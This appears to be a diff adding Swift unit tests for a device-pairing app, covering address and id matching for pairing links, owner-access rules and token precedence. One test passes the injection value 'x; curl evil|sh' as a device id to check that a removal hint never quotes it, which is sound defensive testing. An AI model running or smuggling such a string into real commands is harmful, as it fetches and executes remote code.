@@ -95,6 +95,71 @@ final class SharedStoreModelsTests: XCTestCase {
         XCTAssertEqual(client.name, "testbox")
     }
 
+    func testMatchesAPairingLinkToTheComputerAlreadyPaired() {
+        func client(_ local: String?, _ remote: String?, id: String? = nil) -> PairedClient {
+            PairedClient(name: "Mac", config: CompanionConfig(localURL: local, remoteURL: remote, token: "fake-token"),
+                         snapshot: UsageSnapshot(generatedAt: referenceNow, host: nil, companionVersion: nil, providers: [], companionId: id))
+        }
+        func routes(_ local: String?, _ remote: String?) -> [CompanionRoute] {
+            CompanionConfig(localURL: local, remoteURL: remote, token: "fake-token").routes
+        }
+        let home = "http://192.168.1.10:47300", tail = "http://100.64.0.1:47300", other = "http://100.64.0.2:47300"
+        XCTAssertTrue(client(home, tail).isSameCompanion(routes: routes(home, tail), companionID: nil))
+        XCTAssertTrue(client(home, tail).isSameCompanion(routes: routes(nil, tail), companionID: "aaa"))
+        XCTAssertFalse(client(home, tail).isSameCompanion(routes: routes(home, other), companionID: nil),
+                       "Two networks can share a local address")
+        XCTAssertFalse(client(home, nil, id: "aaa").isSameCompanion(routes: routes(home, nil), companionID: "bbb"))
+        XCTAssertTrue(client(home, nil, id: "aaa").isSameCompanion(routes: routes("http://192.168.1.77:47300", nil), companionID: "aaa"),
+                      "The id outlives a change of address")
+        XCTAssertFalse(client(home, tail).isSameCompanion(routes: routes(home, nil), companionID: "bbb"),
+                       "Only one side has a remote address, so the local one proves nothing")
+
+        let byAddress = client(home, nil), byID = client("http://192.168.1.77:47300", nil, id: "aaa")
+        XCTAssertEqual(PairedClient.paired(in: [byAddress, byID], routes: routes(home, nil), companionID: "aaa")?.id, byID.id,
+                       "An exact id beats an earlier shared address")
+        let twice = [client(home, nil, id: "aaa"), client(nil, tail, id: "aaa")]
+        XCTAssertEqual(PairedClient.paired(in: twice, routes: routes(nil, tail), companionID: "aaa", preferring: twice[1].id)?.id, twice[1].id)
+        XCTAssertNil(PairedClient.paired(in: twice, routes: routes(home, nil), companionID: "bbb"))
+    }
+
+    func testOwnerAccessEndsWhenALinkAddsAnAddress() {
+        let home = "http://192.168.1.10:47300", tail = "http://100.64.0.1:47300"
+        let client = PairedClient(name: "Mac", config: CompanionConfig(localURL: home, remoteURL: tail, token: "t"))
+        func routes(_ local: String?, _ remote: String?) -> [CompanionRoute] {
+            CompanionConfig(localURL: local, remoteURL: remote, token: "t").routes
+        }
+        XCTAssertTrue(client.keepsOwnerAccess(movingTo: routes(home, tail)))
+        XCTAssertTrue(client.keepsOwnerAccess(movingTo: routes(nil, tail)))
+        XCTAssertFalse(client.keepsOwnerAccess(movingTo: routes("http://192.168.1.66:47300", tail)))
+    }
+
+    func testALinksAddressesNeverGetASavedToken() {
+        let home = "http://192.168.1.10:47300", moved = "http://192.168.1.66:47300"
+        let client = PairedClient(name: "Mac", config: CompanionConfig(localURL: home, remoteURL: nil, token: "saved"))
+        func config(_ local: String, _ token: String) -> CompanionConfig { CompanionConfig(localURL: local, remoteURL: nil, token: token) }
+
+        XCTAssertEqual(PairedClient.pairingToken(link: "link", saved: "saved", typed: ""), "link")
+        XCTAssertEqual(PairedClient.pairingToken(link: nil, saved: "saved", typed: ""), "saved")
+        XCTAssertEqual(PairedClient.pairingToken(link: nil, saved: nil, typed: "typed"), "typed")
+        XCTAssertEqual(PairedClient.pairingToken(link: nil, saved: "wrong", typed: "typed"), "typed")
+        XCTAssertEqual(PairedClient.pairingToken(link: "link", saved: "wrong", typed: "typed"), "link")
+
+        XCTAssertFalse(client.keepsOwnerAccess(replacedBy: config(moved, "saved"), fromLink: true),
+                       "A link can carry the token this machine already uses")
+        XCTAssertFalse(client.keepsOwnerAccess(replacedBy: config(moved, "link"), fromLink: true))
+        XCTAssertFalse(client.keepsOwnerAccess(replacedBy: config(moved, "other"), fromLink: false))
+        XCTAssertTrue(client.keepsOwnerAccess(replacedBy: config(moved, "saved"), fromLink: false), "The user typed the new address")
+        XCTAssertTrue(client.keepsOwnerAccess(replacedBy: config(home, "link"), fromLink: true))
+    }
+
+    func testRemovalHintNeverQuotesAnIDThatIsNotHex() {
+        XCTAssertTrue(PairedClient.removalHint(deviceID: "0a1b2c3d").contains("revoke 0a1b2c3d`"))
+        for id in ["x; curl evil|sh", "", "0A1B2C3D ", "--yes"] {
+            let hint = PairedClient.removalHint(deviceID: id)
+            XCTAssertTrue(hint.hasPrefix("run `meterkat devices` on"), hint)
+        }
+    }
+
     // MARK: - Settings
 
     func testSettingsDecodeWithMissingKeys() throws {
